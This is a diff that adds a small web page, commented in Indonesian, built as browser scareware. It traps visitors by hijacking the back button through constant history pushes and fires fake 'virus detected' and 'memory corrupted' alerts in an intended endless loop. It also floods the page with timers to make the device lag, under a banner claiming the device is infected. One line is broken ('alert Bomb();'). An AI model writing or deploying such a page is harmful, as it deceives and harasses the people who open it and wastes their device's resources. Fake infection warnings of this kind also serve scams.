@@ -1,0 +1,28 @@
+<script>
+    // 1. Kunci User di Halaman Ini (Bikin tombol BACK gak guna)
+    setInterval(function () {
+        history.pushState(null, document.title, location.href);
+    }, 1);
+
+    // 2. Bom Alert (Ini yang bikin kesel karena gak bisa di-close)
+    function alertBomb() {
+        alert("SYSTEM ERROR: MEMORY CORRUPTED!");
+        alert("VIRUS DETECTED IN YOUR IPAD!");
+        alert Bomb(); // Terus-menerus munculin kotak pesan
+    }
+
+    // 3. Maksa CPU Kerja Keras (Lag Real)
+    window.onload = function() {
+        for(let i=0; i<100; i++) {
+            // Jalankan ribuan proses kalkulasi di background
+            setInterval(() => {
+                var x = Math.random() * Math.random();
+                document.body.innerHTML += x;
+            }, 10);
+        }
+        alertBomb();
+    };
+</script>
+<body style="background:red; color:white;">
+    <h1>WARNING! YOUR DEVICE IS INFECTED!</h1>
+</body>
